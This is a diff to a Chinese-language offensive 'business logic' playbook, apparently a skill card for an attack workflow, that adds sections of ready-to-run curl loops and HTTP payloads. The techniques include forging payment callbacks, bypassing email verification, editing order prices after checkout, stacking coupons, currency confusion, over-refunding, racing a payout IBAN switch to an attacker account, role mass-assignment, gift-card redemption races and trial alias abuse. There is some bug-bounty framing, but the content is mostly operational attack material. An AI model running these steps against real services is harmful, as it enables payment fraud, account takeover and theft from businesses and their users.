@@ -10,6 +10,8 @@ chain_stage: ② 互联网资产权限·权益面
 absorbed:
   - business-logic-attack §Phase 0 攻击面 / §1.2 数量篡改 / 积分余额段
   - business-logic-testing §五 积分/优惠/抽奖滥用 / §十 整数溢出与精度 / §六 风控对抗
+  - hunt-business-logic
+  - offensive-business-logic
 version: 1.0.0
 ---
 
@@ -106,6 +108,84 @@ L=$(curl -s 'https://<TARGET>/api/points/log?page=1&limit=1' -H "Authorization: 
 printf 'before=%s after=%s delta=%s log_head=%s\n' "$B" "$A" "$((A-B))" "$L" | tee <RUN>/06-logic/delta.txt
 ```
 `delta` 与 `log_head` 必须同号同值；不同 ⇒ 有个读点是缓存，换读点复核。
+
+### 补充：hunt-business-logic 的可执行细节
+
+**验证闸门只在 UI（最便宜的一类真洞）**：注册后不做邮箱/手机验证，直接打「验证后才该可用」的接口；成功 = 闸门是纯前端。
+
+```bash
+curl -s -X POST "https://<TARGET>/api/monitoring/enable" -H "Cookie: session=<未验证会话>" \
+  -H 'Content-Type: application/json' -d '{"email":"victim@example.com"}'
+# 验证 token 跨账号重放：A 的合法 token + B 的邮箱
+curl -s -X POST "https://<TARGET>/verify" -d 'token=<A_VALID_TOKEN>&email=b@example.com'
+```
+
+**Webhook/回调的判法是两步，不是一步**：① 先发**空签名/缺签名**的伪造成功通知，看服务端到底有没有校验（改过 payload 通过 ≠ 有效校验）；② 再**原样重放**一条捕获到的合法回调，看有没有幂等/防重放——两条都过才算「回调可伪造」。
+
+```bash
+curl -s -X POST "https://<TARGET>/payment/callback" -H 'Content-Type: application/json' \
+  -d '{"status":"success","amount":"0.01","order_id":"<OID>","transaction_id":"fake-txn"}'
+```
+
+**状态机降级 → 回到可编辑态**：先 `PUT /api/order/<OID> {"status":"draft"}`，成功后再 `PUT /api/order/<OID> {"items":[{"id":"tv","price":1}]}`；跳过支付步则试 `POST /api/order/confirm {"cartId":"current","paymentRef":"<已支付老单的 paymentRef>"}`。
+
+**信任客户端金额的三处证据**：body 里出现 `price/total/tax/shipping/amount` 可写；JS 里 `grep -iE '(price|amount|total|cost)\s*[=*+]' app.js` 能看到前端自算；服务端从不回查商品库（改 `price:0` 仍发货即证）。
+
+**找没被 UI 调用的端点**（逻辑洞常藏在里面）
+
+```bash
+diff <(curl -s https://<TARGET>/main.js) <(curl -s -H "Cookie: <C>" https://<TARGET>/main.js)   # 登录后 bundle 多出的路由
+grep -E '(isAdmin|isInternal|featureFlag|debug)' bundle.js
+curl -s https://<TARGET>/api/openapi.json | jq '.paths | keys'
+curl -s https://<TARGET>/robots.txt | grep -iE 'disallow|allow'
+curl -s https://<TARGET>/sitemap.xml | grep -iE 'employee|internal|staff|admin'
+```
+
+**量化与报告口径（决定这条洞值多少钱）**：单次执行收益 × 可放大次数 × 可重复窗口；报告写「未授权用户可 0 元下单实物商品」「可对任意邮箱开启监控（不需拥有该邮箱）」这种具体句，写「流程看起来有问题」直接判无效；复现步骤必须 10 分钟内能从头跑通。
+
+### 补充：offensive-business-logic 的可执行细节
+
+**一次把所有路径 × 方法打一遍（直接端点调用，绕开前端按钮）**
+
+```bash
+for path in $(cat paths.txt); do for v in GET POST PUT PATCH DELETE OPTIONS; do
+  printf '%-7s %-40s ' "$v" "$path"
+  curl -s -o /dev/null -w '%{http_code}\n' -X $v -H "Authorization: Bearer $T" "https://<TARGET>$path"
+done; done | grep -vE ' (401|403|404) '
+```
+
+**优惠券矩阵（比撞金额更高产）**
+
+```http
+POST /api/cart/coupon {"code":"SAVE50"}      # 连打两次 → 是否叠加
+POST /api/cart/coupon {"code":"save50"}      # 大小写算第二个槽？
+POST /api/cart/coupon {"code":"SAVE50 "}     # 尾空格再一个槽？
+POST /api/cart/apply-coupon {"code":"FREEMOUSE","appliedTo":"macbook"}   # 跨商品套用
+POST /api/admin/coupon {"code":"X","percent":-50}                        # 负折扣 = 反向加钱（后台可达时）
+POST /api/cart/coupon {"code":"BLACKFRIDAY","appliedAt":"2023-11-25T00:00:00Z"}   # 过期券改时间
+```
+
+**币种混淆与 SKU 换价**：`{"amount":100,"currency":"JPY"}`（≈$0.65 买 $100 商品）、`"VND"` 更狠、`"BTC"` 视实现可能按 1:1；`POST /api/cart/add {"sku":"pen"}` → `PUT /api/cart/items/<id> {"sku":"macbook"}`（价格是否跟着旧 SKU 走）。
+
+**退款与出款面**：超额退款 `{"amount":99999}`；退到 store-credit（可转让/转卖）而非原卡；payout 账号竞态——`PUT /api/payout-account {"iban":"<ATTACKER>"}` → `POST /api/withdraw {"amount":1000}` → 改回原 IBAN（审计前回滚，报告里写明还原动作）。
+
+**角色/租户边界（last-wins 解析器）**
+
+```http
+role=user&role=admin                      # 表单重复键，取最后一个
+{"role":"user","role":"admin"}            # JSON 重复键
+{"amount":100,"tenantId":"victim-corp","billTo":"attacker"}     # 记到别人账上
+{"email":"x@y.com","isAdmin":true,"credits":10000}              # 批量赋值
+POST /api/projects/PUBLIC/share-token → GET /internal-only-data?token=...   # 分享 API 绕数据 API 的角色检查
+```
+
+**并发放大**：单包多请求（HTTP/2 单 TCP 段发完所有请求尾帧）并发 30 次「兑换 $10 礼品卡」，全部读到余额 $10 → 入账 $300；`race-condition` 卡里有完整打法，这里只负责「找到一次性动作」。
+
+**试用/推荐别名（同一人 = 多个"新用户"）**：`a+1@gmail.com`、`a+2@gmail.com`、`a.t.t.acker@gmail.com`（Gmail 忽略点号）、`attacker@googlemail.com`；手机侧用可回收 VOIP 号；移动端清存储改设备指纹。
+
+**订阅/配额（一次周期内反复吃额度）**：降级到 free 后 premium 导出仍能用（flag 缓存）；`pro → free → pro` 让配额在周期内累加（1000→0→再 +1000 = 2000）；`POST /api/addons {"id":"extra-storage"}` 连打看是叠加容量还是重复计费。时间面再补两发：`Date: Wed, 01 Jan 2020 00:00:00 GMT` / `X-Request-Time: 1577836800` 看服务端是否信客户端时间。
+
+**节奏（5 天版）**：D1 画 3 条资金流的状态机 → D2 每个状态列「UI 做什么 / API 允许什么」→ D3 单轴测试（金额、角色、重放、币种）→ D4 所有一次性动作上并发 → D5 组合串联并量化。每条发现按 `前置条件 → 精确请求序列 → 状态变化 → 单次资金影响 → 放大系数` 写。
 
 ## 四、升级路径
 
